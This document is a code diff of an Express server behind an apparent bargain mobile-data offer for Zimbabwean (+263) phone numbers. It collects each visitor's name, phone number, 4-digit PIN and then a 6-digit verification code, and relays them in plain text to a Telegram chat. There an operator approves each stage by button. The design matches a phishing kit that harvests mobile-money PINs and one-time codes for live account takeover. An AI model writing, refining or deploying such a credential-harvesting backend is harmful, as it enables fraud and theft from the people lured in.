@@ -1,295 +1,151 @@
-const express = require("express");
-const path = require("path");
-const crypto = require("crypto");
+const express = require('express');
+const crypto = require('crypto');
+const path = require('path');
 
 const app = express();
-
 app.use(express.json());
-app.use(express.static(path.join(__dirname, "public")));
+app.use(express.urlencoded({ extended: true }));
+app.use(express.static(path.join(__dirname, 'public')));
 
 const PORT = process.env.PORT || 10000;
 const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-const ADMIN_ID = process.env.ADMIN_TELEGRAM_USER_ID;
-
+const ADMIN_ID = String(process.env.ADMIN_TELEGRAM_USER_ID || '');
 const applications = new Map();
 
-async function sendTelegram(method, data) {
-  const response = await fetch(
-    `https://api.telegram.org/bot${BOT_TOKEN}/${method}`,
-    {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(data)
-    }
-  );
+const packages = {
+  '5GB Free Trial': { price: 'Free', duration: '2 days' },
+  '15GB': { price: '$1', duration: '7 days' },
+  '35GB': { price: '$2', duration: '14 days' },
+  '50GB': { price: '$3', duration: '21 days' },
+  'Monthly Unlimited': { price: '$4', duration: '30 days' },
+  '5G Monthly Unlimited': { price: '$5.50', duration: '30 days' }
+};
 
+async function telegram(method, body) {
+  if (!BOT_TOKEN || !CHAT_ID) throw new Error('Telegram environment variables are missing.');
+  const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(body)
+  });
   const result = await response.json();
-
-  if (!result.ok) {
-    throw new Error(result.description);
-  }
-
+  if (!result.ok) throw new Error(result.description || 'Telegram request failed.');
   return result.result;
 }
 
 function decisionButtons(stage, id) {
+  const final = stage === 'final';
   return {
     inline_keyboard: [[
-      {
-        text: "✓ ACCEPT",
-        callback_data: `accept:${stage}:${id}`
-      },
-      {
-        text: "✕ REJECT",
-        callback_data: `reject:${stage}:${id}`
-      }
+      { text: final ? 'FINAL ACCEPT' : 'ACCEPT', callback_data: `accept:${stage}:${id}` },
+      { text: final ? 'FINAL REJECT' : 'REJECT', callback_data: `reject:${stage}:${id}` }
     ]]
   };
 }
 
-// STAGE 1: Customer application
-app.post("/api/applications", async (req, res) => {
+function customerSummary(item, includeCodes = true) {
+  return [
+    `Name: ${item.name}`,
+    `Phone: ${item.phone}`,
+    `Package: ${item.packageName} (${item.packagePrice}, ${item.packageDuration})`,
+    ...(includeCodes && item.pin ? [`🔐 PIN: ${item.pin}`] : []),
+    ...(includeCodes && item.verificationCode ? [`🔢 Verification Code: ${item.verificationCode}`] : [])
+  ].join('\n');
+}
+
+app.post('/api/applications', async (req, res) => {
   try {
-    const name = String(req.body.name || "").trim();
-    const phone = String(req.body.phone || "").trim();
-    const pin = String(req.body.pin || "").trim();
-
-    if (name.length < 2) {
-      return res.status(400).json({
-        error: "Enter your full name."
-      });
+    const { name, phone, pin, packageName } = req.body || {};
+    const selectedPackage = packages[packageName];
+    if (!name || !phone || !/^\+263\d{9}$/.test(phone) || !/^\d{4}$/.test(String(pin || '')) || !selectedPackage) {
+      return res.status(400).json({ error: 'Please enter your name, a valid +263 phone number, a 4-digit PIN reference and select a package.' });
     }
-
-    if (!/^\+263\d{7,9}$/.test(phone)) {
-      return res.status(400).json({
-        error: "Enter a valid +263 phone number."
-      });
-    }
-
-    if (!/^\d{4}$/.test(pin)) {
-      return res.status(400).json({
-        error: "Enter your 4-digit PIN."
-      });
-    }
-
     const id = crypto.randomUUID();
-
-    const application = {
-      id,
-      name,
-      phone,
-      pin,
-      verificationCode: null,
-      status: "pending",
-      firstMessageId: null,
-      secondMessageId: null
+    const item = {
+      id, name: String(name).trim(), phone, pin: String(pin), packageName,
+      packagePrice: selectedPackage.price, packageDuration: selectedPackage.duration,
+      status: 'pending', createdAt: Date.now()
     };
-
-    applications.set(id, application);
-
-    const message =
-      "NEW CUSTOMER APPLICATION\n\n" +
-      `👤 Name: ${name}\n` +
-      `📱 Phone: ${phone}\n` +
-      `🔐 PIN: ${pin}\n\n` +
-      "Status: Waiting for first approval";
-
-    const sent = await sendTelegram("sendMessage", {
+    applications.set(id, item);
+    const message = await telegram('sendMessage', {
       chat_id: CHAT_ID,
-      text: message,
-      reply_markup: decisionButtons("first", id)
+      text: `NEW CUSTOMER APPLICATION\n\n${customerSummary(item)}`,
+      reply_markup: decisionButtons('first', id)
     });
-
-    application.firstMessageId = sent.message_id;
-
-    res.json({
-      applicationId: id,
-      status: "pending"
-    });
-
+    item.firstMessageId = message.message_id;
+    res.json({ id, status: item.status });
   } catch (error) {
     console.error(error);
-    res.status(500).json({
-      error: "Submission failed. Please try again."
-    });
+    res.status(500).json({ error: 'Could not submit application. Please try again.' });
   }
 });
 
-// STAGE 2: Customer submits the six-digit reference
-app.post("/api/verification", async (req, res) => {
+app.post('/api/verification', async (req, res) => {
   try {
-    const id = String(req.body.applicationId || "");
-    const verificationCode = String(
-      req.body.verificationCode || ""
-    ).trim();
-
-    const application = applications.get(id);
-
-    if (!application) {
-      return res.status(404).json({
-        error: "Application not found."
-      });
-    }
-
-    if (application.status !== "first_accepted") {
-      return res.status(409).json({
-        error: "Your application is not ready for verification."
-      });
-    }
-
-    if (!/^\d{6}$/.test(verificationCode)) {
-      return res.status(400).json({
-        error: "Enter your 6-digit verification code."
-      });
-    }
-
-    const message =
-      "SECOND-STAGE VERIFICATION\n\n" +
-      `👤 Name: ${application.name}\n` +
-      `📱 Phone: ${application.phone}\n` +
-      `🔐 PIN: ${application.pin}\n` +
-      `🔢 Verification Code: ${verificationCode}\n\n` +
-      "Status: Waiting for final approval";
-
-    const sent = await sendTelegram("sendMessage", {
+    const { id, verificationCode } = req.body || {};
+    const item = applications.get(id);
+    if (!item || item.status !== 'first_accepted') return res.status(400).json({ error: 'The first stage has not been accepted.' });
+    if (!/^\d{6}$/.test(String(verificationCode || ''))) return res.status(400).json({ error: 'Enter a 6-digit Verification Code.' });
+    item.verificationCode = String(verificationCode);
+    item.status = 'verification_pending';
+    const message = await telegram('sendMessage', {
       chat_id: CHAT_ID,
-      text: message,
-      reply_markup: decisionButtons("final", id)
+      text: `SECOND-STAGE VERIFICATION\n\n${customerSummary(item)}`,
+      reply_markup: decisionButtons('final', id)
     });
-
-    application.verificationCode = verificationCode;
-    application.secondMessageId = sent.message_id;
-    application.status = "verification_pending";
-
-    res.json({
-      status: "verification_pending"
-    });
-
+    item.finalMessageId = message.message_id;
+    res.json({ status: item.status });
   } catch (error) {
     console.error(error);
-    res.status(500).json({
-      error: "Verification submission failed. Please try again."
-    });
+    res.status(500).json({ error: 'Could not submit verification code. Please try again.' });
   }
 });
 
-// CUSTOMER STATUS
-app.get("/api/status/:id", (req, res) => {
-  const application = applications.get(req.params.id);
-
-  if (!application) {
-    return res.status(404).json({
-      error: "Application not found."
-    });
-  }
-
-  res.json({
-    status: application.status
-  });
+app.get('/api/status/:id', (req, res) => {
+  const item = applications.get(req.params.id);
+  if (!item) return res.status(404).json({ error: 'Application not found.' });
+  res.json({ status: item.status });
 });
 
-// TELEGRAM APPROVAL WEBHOOK
-app.post("/telegram/webhook", async (req, res) => {
+app.post('/telegram/webhook', async (req, res) => {
   try {
-    const callback = req.body.callback_query;
-
-    if (!callback) {
+    const callback = req.body && req.body.callback_query;
+    if (!callback) return res.sendStatus(200);
+    if (String(callback.from.id) !== ADMIN_ID) {
+      await telegram('answerCallbackQuery', { callback_query_id: callback.id, text: 'You are not authorised to approve this application.', show_alert: true });
       return res.sendStatus(200);
     }
-
-    if (
-      !ADMIN_ID ||
-      String(callback.from.id) !== String(ADMIN_ID)
-    ) {
-      await sendTelegram("answerCallbackQuery", {
-        callback_query_id: callback.id,
-        text: "You are not authorized."
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const match =
-      /^(accept|reject):(first|final):([a-f0-9-]{36})$/.exec(
-        callback.data || ""
-      );
-
+    const match = /^(accept|reject):(first|final):([a-f0-9-]{36})$/.exec(callback.data || '');
     if (!match) {
+      await telegram('answerCallbackQuery', { callback_query_id: callback.id, text: 'Invalid action.' });
       return res.sendStatus(200);
     }
-
     const [, decision, stage, id] = match;
-    const application = applications.get(id);
-
-    if (!application) {
-      await sendTelegram("answerCallbackQuery", {
-        callback_query_id: callback.id,
-        text: "Application not found."
-      });
-
+    const item = applications.get(id);
+    const expected = stage === 'first' ? 'pending' : 'verification_pending';
+    if (!item || item.status !== expected) {
+      await telegram('answerCallbackQuery', { callback_query_id: callback.id, text: 'This application has already been handled or is not at this stage.' });
       return res.sendStatus(200);
     }
-
-    if (
-      (stage === "first" && application.status !== "pending") ||
-      (stage === "final" &&
-        application.status !== "verification_pending")
-    ) {
-      await sendTelegram("answerCallbackQuery", {
-        callback_query_id: callback.id,
-        text: "This decision has already been processed."
-      });
-
-      return res.sendStatus(200);
-    }
-
-    if (stage === "first") {
-      application.status =
-        decision === "accept" ? "first_accepted" : "rejected";
-    } else {
-      application.status =
-        decision === "accept" ? "accepted" : "rejected";
-    }
-
-    await sendTelegram("answerCallbackQuery", {
-      callback_query_id: callback.id,
-      text: decision === "accept"
-        ? "Application accepted."
-        : "Application rejected."
+    if (decision === 'reject') item.status = 'rejected';
+    else item.status = stage === 'first' ? 'first_accepted' : 'accepted';
+    await telegram('answerCallbackQuery', { callback_query_id: callback.id, text: decision === 'accept' ? 'Accepted.' : 'Rejected.' });
+    const stageLabel = stage === 'first' ? 'FIRST STAGE' : 'FINAL STAGE';
+    const statusLabel = decision === 'reject' ? 'REJECTED' : (stage === 'first' ? 'FIRST STAGE ACCEPTED' : 'APPLICATION ACCEPTED');
+    await telegram('editMessageText', {
+      chat_id: callback.message.chat.id,
+      message_id: callback.message.message_id,
+      text: `${stageLabel} — ${statusLabel}\n\n${customerSummary(item)}`
     });
-
-    const updatedMessage =
-      `${stage === "first" ? "FIRST-STAGE" : "FINAL"} ` +
-      `${decision.toUpperCase()}\n\n` +
-      `👤 Name: ${application.name}\n` +
-      `📱 Phone: ${application.phone}\n` +
-      `🔐 PIN: ${application.pin}\n` +
-      (application.verificationCode
-        ? `🔢 Verification Code: ${application.verificationCode}\n`
-        : "") +
-      `\nStatus: ${application.status.toUpperCase()}`;
-
-    await sendTelegram("editMessageText", {
-      chat_id: CHAT_ID,
-      message_id: stage === "first"
-        ? application.firstMessageId
-        : application.secondMessageId,
-      text: updatedMessage
-    });
-
     res.sendStatus(200);
-
   } catch (error) {
     console.error(error);
     res.sendStatus(200);
   }
 });
 
-app.get("/health", (req, res) => {
-  res.json({ status: "running" });
-});
+app.get('/health', (req, res) => res.json({ ok: true }));
+app.get('*', (req, res) => res.sendFile(path.join(__dirname, 'public', 'index.html')));
 
-app.listen(PORT, () => {
-  console.log(`Server running on port ${PORT}`);
-});
+app.listen(PORT, () => console.log(`Server running on port ${PORT}`));
